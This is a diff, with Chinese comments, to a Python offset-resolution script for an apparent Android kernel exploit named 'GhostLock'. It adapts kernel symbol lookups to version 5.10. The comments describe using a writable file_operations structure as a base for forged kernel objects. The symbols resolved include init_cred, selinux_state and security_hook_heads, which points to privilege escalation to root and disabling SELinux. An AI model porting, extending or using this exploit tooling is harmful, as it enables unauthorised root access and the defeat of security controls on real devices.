@@ -39,8 +39,12 @@ import sys
 #   · random_boot_id_data —— 5.10 里 boot_id 是 random_table 里的静态项
 #   · panic_scratch —— 5.10 是 static char，符号表无
 SYMBOLS = {
-    "RANDOM_MISC_FOPS_OFF":        ["random_misc_fops", "misc_fops_random"],
-    "ASHMEM_MISC_FOPS_OFF":        ["ashmem_misc_fops", "misc_fops_ashmem"],
+    # 5.10 里 random 的 misc 设备结构是 static，符号表只有通用的 misc_fops。
+    # GhostLock 用它是为了拿一个可写的 file_operations 做伪造基座，
+    # 用 misc_fops 等价（同样是全局 .data 里的 file_operations）。
+    "RANDOM_MISC_FOPS_OFF":        ["random_misc_fops", "misc_fops"],
+    # ashmem 的 misc 设备在 5.10 叫 ashmem_misc（不是 ashmem_misc_fops）
+    "ASHMEM_MISC_FOPS_OFF":        ["ashmem_misc_fops", "ashmem_misc"],
     "ASHMEM_FOPS_OFF":             ["ashmem_fops"],
     "ASHMEM_IOCTL_OFF":            ["ashmem_ioctl"],
     "ASHMEM_COMPAT_IOCTL_OFF":     ["ashmem_compat_ioctl", "ashmem_ioctl"],
@@ -51,8 +55,8 @@ SYMBOLS = {
     "ASHMEM_READ_ITER_OFF":        ["ashmem_read_iter"],
     "CONFIGFS_READ_FILE_OFF":      ["configfs_read_file"],
     "CONFIGFS_WRITE_BIN_FILE_OFF": ["configfs_write_bin_file"],
-    "COPY_SPLICE_READ_OFF":        ["copy_splice_read", "generic_file_splice_read",
-                                    "filemap_splice_read"],
+    # 5.10 没有 copy_splice_read，对应的是 generic_file_splice_read
+    "COPY_SPLICE_READ_OFF":        ["copy_splice_read", "generic_file_splice_read"],
     "NOOP_LLSEEK_OFF":             ["noop_llseek"],
 
     "INIT_CRED_OFF":               ["init_cred"],
@@ -61,11 +65,14 @@ SYMBOLS = {
     "EMPTY_ZERO_PAGE_OFF":         ["empty_zero_page"],
     "ROOT_TASK_GROUP_OFF":         ["root_task_group"],
     "SELINUX_BLOB_SIZES_OFF":      ["selinux_blob_sizes"],
+    # 5.10 把 enforcing 收进了 struct selinux_state（全局变量），
+    # 不再是独立的 selinux_enforcing 符号。成员偏移见 CONTAINER_FIXUPS。
     "SELINUX_ENFORCING_OFF":       ["selinux_enforcing", "selinux_state"],
     "SECURITY_HOOK_HEADS_OFF":     ["security_hook_heads"],
     "KMALLOC_CACHES_OFF":          ["kmalloc_caches"],
     "ANON_PIPE_BUF_OPS_OFF":       ["anon_pipe_buf_ops"],
 
+    # boot_id 的数据挂在 random_table 里（5.10 的随机数 sysctl 表）
     "SLIDE_RANDOM_BOOT_ID_DATA_OFF": ["random_boot_id_data", "boot_id_data",
                                       "random_table"],
     "SLIDE_SYSCTL_BOOTID_OFF":       ["sysctl_bootid"],
